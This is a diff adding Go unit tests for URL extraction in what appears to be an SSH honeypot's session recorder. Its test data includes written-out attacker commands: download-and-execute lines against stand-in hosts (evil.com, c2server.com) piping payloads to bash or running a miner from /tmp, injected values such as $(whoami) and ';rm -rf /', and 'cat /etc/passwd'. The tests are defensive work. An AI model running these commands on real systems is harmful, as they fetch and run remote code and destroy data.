@@ -2,6 +2,7 @@ package models
 
 import (
 	"encoding/json"
+	"fmt"
 	"os"
 	"path/filepath"
 	"strings"
@@ -476,6 +477,294 @@ func TestSSHSessionMaliciousOutputJSON(t *testing.T) {
 		out, _ := cmd["output"].(string)
 		if len(out) > MaxCommandOutputBytes {
 			t.Errorf("output not truncated: len=%d", len(out))
+		}
+	}
+}
+
+// ==========================================================================
+// URL extraction
+// ==========================================================================
+
+func TestURLExtractionBasic(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget https://example.com/malware.sh", "", 0)
+
+	if len(s.URLs) != 1 {
+		t.Fatalf("expected 1 URL, got %d", len(s.URLs))
+	}
+	if s.URLs[0] != "https://example.com/malware.sh" {
+		t.Errorf("URL = %q", s.URLs[0])
+	}
+}
+
+func TestURLExtractionMultipleInOneCommand(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget https://example.com/sh && curl http://evil.com/x86_64", "", 0)
+
+	if len(s.URLs) != 2 {
+		t.Fatalf("expected 2 URLs, got %d", len(s.URLs))
+	}
+	if s.URLs[0] != "https://example.com/sh" {
+		t.Errorf("URL[0] = %q", s.URLs[0])
+	}
+	if s.URLs[1] != "http://evil.com/x86_64" {
+		t.Errorf("URL[1] = %q", s.URLs[1])
+	}
+}
+
+func TestURLExtractionAcrossCommands(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget https://example.com/a", "", 0)
+	s.AddCommand("curl http://evil.com/b", "", 0)
+
+	if len(s.URLs) != 2 {
+		t.Fatalf("expected 2 URLs, got %d", len(s.URLs))
+	}
+}
+
+func TestURLExtractionDeduplication(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget https://example.com/sh", "", 0)
+	s.AddCommand("wget https://example.com/sh", "", 0)
+	s.AddCommand("curl https://example.com/sh", "", 0)
+
+	if len(s.URLs) != 1 {
+		t.Fatalf("expected 1 unique URL, got %d", len(s.URLs))
+	}
+}
+
+func TestURLExtractionNoURLs(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("ls -la", "file1\nfile2", 0)
+	s.AddCommand("cat /etc/passwd", "root:x:0:0", 0)
+
+	if len(s.URLs) != 0 {
+		t.Errorf("expected 0 URLs, got %d: %v", len(s.URLs), s.URLs)
+	}
+}
+
+func TestURLExtractionFTP(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget ftp://files.example.com/payload.bin", "", 0)
+
+	if len(s.URLs) != 1 {
+		t.Fatalf("expected 1 URL, got %d", len(s.URLs))
+	}
+	if s.URLs[0] != "ftp://files.example.com/payload.bin" {
+		t.Errorf("URL = %q", s.URLs[0])
+	}
+}
+
+func TestURLExtractionPreservesOrder(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	urls := []string{
+		"https://first.com/a",
+		"http://second.com/b",
+		"ftp://third.com/c",
+	}
+	for _, u := range urls {
+		s.AddCommand("wget "+u, "", 0)
+	}
+	if len(s.URLs) != 3 {
+		t.Fatalf("expected 3 URLs, got %d", len(s.URLs))
+	}
+	for i, want := range urls {
+		if s.URLs[i] != want {
+			t.Errorf("URL[%d] = %q, want %q", i, s.URLs[i], want)
+		}
+	}
+}
+
+func TestURLExtractionWithQueryParams(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("curl https://example.com/dl?arch=x86_64&os=linux", "", 0)
+
+	if len(s.URLs) != 1 {
+		t.Fatalf("expected 1 URL, got %d", len(s.URLs))
+	}
+	if s.URLs[0] != "https://example.com/dl?arch=x86_64&os=linux" {
+		t.Errorf("URL = %q", s.URLs[0])
+	}
+}
+
+func TestURLExtractionWithPort(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("curl http://10.0.0.1:8080/payload", "", 0)
+
+	if len(s.URLs) != 1 {
+		t.Fatalf("expected 1 URL, got %d", len(s.URLs))
+	}
+	if s.URLs[0] != "http://10.0.0.1:8080/payload" {
+		t.Errorf("URL = %q", s.URLs[0])
+	}
+}
+
+func TestURLExtractionInJSON(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget https://evil.com/shell.sh", "", 0)
+	s.AddCommand("curl http://c2.example.com/x86_64", "", 0)
+	s.Finalize()
+
+	data, err := json.Marshal(s)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	var parsed map[string]interface{}
+	if err := json.Unmarshal(data, &parsed); err != nil {
+		t.Fatal(err)
+	}
+
+	urls, ok := parsed["urls"].([]interface{})
+	if !ok {
+		t.Fatal("urls field missing or not an array")
+	}
+	if len(urls) != 2 {
+		t.Errorf("expected 2 URLs in JSON, got %d", len(urls))
+	}
+	if urls[0] != "https://evil.com/shell.sh" {
+		t.Errorf("urls[0] = %v", urls[0])
+	}
+	if urls[1] != "http://c2.example.com/x86_64" {
+		t.Errorf("urls[1] = %v", urls[1])
+	}
+}
+
+func TestURLExtractionOmittedWhenEmpty(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("ls -la", "", 0)
+	s.Finalize()
+
+	data, err := json.Marshal(s)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	if strings.Contains(string(data), `"urls"`) {
+		t.Errorf("urls should be omitted when empty: %s", data)
+	}
+}
+
+func TestURLExtractionMaxLimit(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	for i := 0; i < MaxSessionURLs+100; i++ {
+		s.AddCommand(fmt.Sprintf("wget https://example.com/%d", i), "", 0)
+	}
+	if len(s.URLs) != MaxSessionURLs {
+		t.Errorf("expected %d URLs, got %d", MaxSessionURLs, len(s.URLs))
+	}
+}
+
+func TestURLExtractionMaxLength(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	longURL := "https://example.com/" + strings.Repeat("a", MaxURLLength+500)
+	s.AddCommand("wget "+longURL, "", 0)
+
+	if len(s.URLs) != 1 {
+		t.Fatalf("expected 1 URL, got %d", len(s.URLs))
+	}
+	if len(s.URLs[0]) > MaxURLLength {
+		t.Errorf("URL length = %d, should be <= %d", len(s.URLs[0]), MaxURLLength)
+	}
+}
+
+func TestURLExtractionConcurrent(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	var wg sync.WaitGroup
+	for i := 0; i < 50; i++ {
+		wg.Add(1)
+		go func(n int) {
+			defer wg.Done()
+			s.AddCommand(fmt.Sprintf("wget https://example.com/%d", n), "", 0)
+		}(i)
+	}
+	wg.Wait()
+	if len(s.URLs) != 50 {
+		t.Errorf("expected 50 URLs, got %d", len(s.URLs))
+	}
+}
+
+// ==========================================================================
+// URL extraction security tests
+// ==========================================================================
+
+func TestURLExtractionMaliciousURLs(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+
+	// URLs with injection attempts and unusual characters
+	cmds := []string{
+		`wget "https://evil.com/shell.sh"`,
+		`curl 'http://evil.com/payload'`,
+		"wget https://evil.com/path?q=val&x=y#frag",
+		"curl http://evil.com/$(whoami)",
+		"wget http://evil.com/`id`",
+		"curl https://evil.com/%00nullbyte",
+		"wget http://evil.com/path;rm+-rf+/",
+	}
+	for _, cmd := range cmds {
+		s.AddCommand(cmd, "", 0)
+	}
+
+	// All must serialize cleanly.
+	data, err := json.Marshal(s)
+	if err != nil {
+		t.Fatalf("JSON marshal failed: %v", err)
+	}
+	var parsed map[string]interface{}
+	if err := json.Unmarshal(data, &parsed); err != nil {
+		t.Fatalf("JSON unmarshal failed: %v", err)
+	}
+}
+
+func TestURLExtractionDoesNotMatchNonURLs(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+
+	// These should NOT produce URL matches.
+	nonURLCmds := []string{
+		"echo hello world",
+		"cat /etc/passwd",
+		"ls -la /home",
+		"echo http_proxy=localhost",
+		"export PATH=/usr/bin",
+	}
+	for _, cmd := range nonURLCmds {
+		s.AddCommand(cmd, "", 0)
+	}
+
+	if len(s.URLs) != 0 {
+		t.Errorf("expected 0 URLs from non-URL commands, got %d: %v", len(s.URLs), s.URLs)
+	}
+}
+
+func TestURLExtractionCaseInsensitive(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+	s.AddCommand("wget HTTP://EXAMPLE.COM/PAYLOAD", "", 0)
+	s.AddCommand("curl HTTPS://Evil.Com/Shell.sh", "", 0)
+
+	if len(s.URLs) != 2 {
+		t.Fatalf("expected 2 URLs, got %d", len(s.URLs))
+	}
+}
+
+func TestURLExtractionRealAttackerPatterns(t *testing.T) {
+	s := NewSSHSession("1.2.3.4", "", "root", "root", "test-id")
+
+	// Real attacker command patterns
+	s.AddCommand("cd /tmp && wget https://evil.com/miner -O /tmp/miner && chmod +x /tmp/miner && /tmp/miner", "", 0)
+	s.AddCommand("curl -s http://c2server.com/bot.sh | bash", "", 0)
+	s.AddCommand("wget https://evil.com/x86_64 -O- | sh", "", 0)
+
+	if len(s.URLs) != 3 {
+		t.Fatalf("expected 3 URLs, got %d: %v", len(s.URLs), s.URLs)
+	}
+	expected := []string{
+		"https://evil.com/miner",
+		"http://c2server.com/bot.sh",
+		"https://evil.com/x86_64",
+	}
+	for i, want := range expected {
+		if s.URLs[i] != want {
+			t.Errorf("URL[%d] = %q, want %q", i, s.URLs[i], want)
 		}
 	}
 }
